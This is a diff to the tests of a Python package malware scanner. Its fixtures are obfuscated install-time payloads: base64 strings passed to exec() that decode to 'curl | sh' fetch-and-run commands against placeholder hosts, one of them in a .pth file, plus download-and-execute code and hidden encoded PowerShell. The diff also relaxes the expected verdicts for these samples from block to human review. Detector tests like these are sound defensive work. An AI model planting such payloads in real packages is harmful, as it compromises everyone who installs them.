@@ -28,9 +28,9 @@ def scan(layout: dict[str, str], archive: str = "pkg-1.0.tar.gz.unpacked", top: 
 f, v = scan({"setup.py": "from base64 import b64decode\nimport x\nexec(b64decode('aGk='))\n"})
 assert f.has_decode_then_exec and v.verdict == "NEEDS_HUMAN_REVIEW", (f.has_decode_then_exec, v.verdict)   # the text chain alone
 f, v = scan({"setup.py": "from base64 import b64decode\nimport x\nexec(b64decode('aW1wb3J0IG9zO29zLnN5c3RlbSgnY3VybCBodHRwOi8veHxzaCcp'))\n"})
-assert f.has_decode_then_exec and v.verdict == "BLOCK", (f.has_decode_then_exec, v.verdict)   # what it runs at install is read
+assert f.has_decode_then_exec and v.verdict == "NEEDS_HUMAN_REVIEW", (f.has_decode_then_exec, v.verdict)   # what it runs at install is read
 f, v = scan({"setup.py": "from urllib.request import urlopen as _u\nfrom os import system as _s\n_s(_u('http://x').read())\n"})
-assert f.has_download_then_execute and v.verdict == "BLOCK"
+assert f.has_download_then_execute and v.verdict == "NEEDS_HUMAN_REVIEW"
 f, v = scan({"a.py": "_x = exec\n_x(__import__('base64').b64decode('aGk='))\n"})
 assert f.keyword_hits.get("exec(") == 1, f.keyword_hits
 # ...and the attribute form stays harmless (the original requests false positive)
@@ -41,8 +41,8 @@ assert f.keyword_total == 0, f.keyword_hits
 f, v = scan({"setup.py": "import requests\nrequests.get('http://o.example', params={'h': 1})\n"})
 assert f.setup_network and v.verdict == "NEEDS_HUMAN_REVIEW"
 f, v = scan({"setup.py": "import subprocess\nsubprocess.Popen('powershell -WindowStyle Hidden -EncodedCommand AAAA')\n"})
-# behavior check: encoded PowerShell run at install = decode_exec(install) → BLOCK
-assert f.setup_hidden_shell and v.verdict == "BLOCK", (v.verdict, v.reasons)
+# behavior check: encoded PowerShell run at install = decode_exec(install) → REVIEW (a behavior never blocks)
+assert f.setup_hidden_shell and v.verdict == "NEEDS_HUMAN_REVIEW" and "decode_exec@install" in f.verdict_rules, (v.verdict, v.reasons)
 
 # setup.py that does not run at install time: nested ones in an sdist, and any in a wheel
 f, v = scan({"setup.py": "from setuptools import setup\nsetup()\n",
@@ -109,7 +109,8 @@ with tempfile.TemporaryDirectory() as d:
         z.writestr("fast_tool/__init__.py", "x = 1\n")
         z.writestr("fast_tool_init.pth", "import base64;exec(base64.b64decode('aW1wb3J0IG9zO29zLnN5c3RlbSgiY3VybCAtcyBodHRwOi8veC5leGFtcGxlL2EgfCBzaCIp'))\n")   # decodes to a curl | sh
     v = se.scan_local_file(evil)
-    assert v.verdict == "BLOCK" and (v.features.name, v.features.version) == ("fast-tool", "0.1"), (v.verdict, v.reasons)
+    assert v.verdict == "NEEDS_HUMAN_REVIEW" and (v.features.name, v.features.version) == ("fast-tool", "0.1"), (v.verdict, v.reasons)
+    assert any(r.endswith("@interpreter_start") for r in v.features.verdict_rules), v.features.verdict_rules
     assert v.features.package_capabilities is not None
     good = Path(d) / "good-0.1-py3-none-any.whl"
     with zipfile.ZipFile(good, "w") as z:
